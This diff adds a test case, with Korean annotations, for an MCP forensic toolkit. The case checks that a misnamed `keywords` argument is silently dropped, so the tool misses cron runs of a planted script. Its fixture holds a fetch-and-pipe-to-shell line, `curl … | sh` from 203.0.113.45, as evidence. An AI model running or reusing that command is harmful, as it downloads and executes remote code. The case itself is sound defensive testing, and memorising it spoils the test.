@@ -1,0 +1,59 @@
+# Matrix case P2060-006: mcp-forensic-toolkit's FastMCP argument model drops
+# keys that are not in a tool's input schema with no error (MCP SDK default).
+# correlate_file_and_logs given `keywords: "CRON"` instead of `keyword`
+# searches the syslog for its default keyword "modified" and reports no
+# correlation; the same call with `keyword: "CRON"` finds the cron job that
+# runs the planted script.
+case_id: P2060-006
+problem: P2060
+server: mcp-forensic-toolkit
+variant: mcp-forensic-toolkit-b81db06
+commit: b81db06088b2b5a3003549c98592fde40f8f3c58
+display: multi-call
+level: mcp
+realism: possible
+realism_ko: "검색어를 여러 개 넣고 싶을 때 `keyword` 대신 `keywords`를 쓰는 모델 실수는 실제로 생긴다. 서버가 거부하지 않으니 모델은 그 조건으로 찾았다고 여긴다."
+coverage: full
+summary: correlate_file_and_logs called with `keywords` "CRON" (not in its schema) drops the argument with no error, searches for the default "modified" and returns correlation_found false, while keyword "CRON" finds the cron entries that run the script.
+summary_ko: "`correlate_file_and_logs`에 검색어를 `keywords`로 주었더니 서버가 말없이 버리고 기본값 \"modified\"로 찾았다. 결과는 연관 없음이다."
+symptom_ko: "`keywords: \"CRON\"`을 넣어 불렀다. 서버는 이 인자를 버리고 \"modified\"로 syslog를 찾는다. 응답은 오류 없이 `correlation_found: false`다. 같은 검색어를 `keyword`로 주면 update.sh를 돌린 cron 기록 3줄이 나오고 `correlation_found: true`다."
+expected_ko: "정의에 없는 인자는 오류로 거부해야 한다. 그래야 모델이 인자 이름을 고쳐 다시 부른다."
+impact_ko: "모델은 CRON으로 찾았는데 스크립트와 연관된 기록이 없다고 볼 수 있다. 공격자가 심은 cron 작업을 놓칠 수 있다."
+setup_ko: "웹 서버에서 공격자가 심은 /opt/app/update.sh를 증거로 두었다. 분석 호스트의 syslog에는 이 스크립트를 10분마다 돌린 CRON 기록이 있다."
+fixture:
+  - path: web01/opt/app/update.sh
+    mtime: "2026-03-14T03:05:12Z"
+    text: |
+      #!/bin/sh
+      curl -fsS http://203.0.113.45/k.sh | sh >/dev/null 2>&1
+  - path: syslog
+    root: db
+    text: |
+      Mar 14 03:00:01 web01 CRON[20388]: (root) CMD (command -v debian-sa1 > /dev/null && debian-sa1 1 1)
+      Mar 14 03:05:14 web01 systemd[1]: Started Session 412 of User root.
+      Mar 14 03:10:01 web01 CRON[20411]: (root) CMD (/opt/app/update.sh >/dev/null 2>&1)
+      Mar 14 03:17:01 web01 CRON[20430]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+      Mar 14 03:20:01 web01 CRON[20452]: (root) CMD (/opt/app/update.sh >/dev/null 2>&1)
+      Mar 14 03:25:33 web01 systemd[1]: session-412.scope: Deactivated successfully.
+      Mar 14 03:30:01 web01 CRON[20479]: (root) CMD (/opt/app/update.sh >/dev/null 2>&1)
+steps:
+  - tool: correlate_file_and_logs
+    note_ko: "결함 호출: 검색어를 `keywords`로 주기"
+    args:
+      filename: ${EVIDENCE}/web01/opt/app/update.sh
+      keywords: CRON
+  - tool: correlate_file_and_logs
+    note_ko: "비교 호출: 같은 검색어를 `keyword`로 주기"
+    args:
+      filename: ${EVIDENCE}/web01/opt/app/update.sh
+      keyword: CRON
+expect:
+  - step: 1
+    note_ko: "오류가 아니다"
+    is_error: false
+  - step: 1
+    note_ko: "CRON이 아니라 기본값 modified로 찾았고 연관이 없다고 한다"
+    regex: '"keyword":\s*"modified"[\s\S]*"No matching entries found\."[\s\S]*"correlation_found":\s*false'
+  - step: 2
+    note_ko: "keyword로 주면 update.sh를 돌린 cron 기록이 나오고 연관이 있다"
+    regex: 'CRON\[20411\]: \(root\) CMD \(/opt/app/update\.sh[\s\S]*"correlation_found":\s*true'
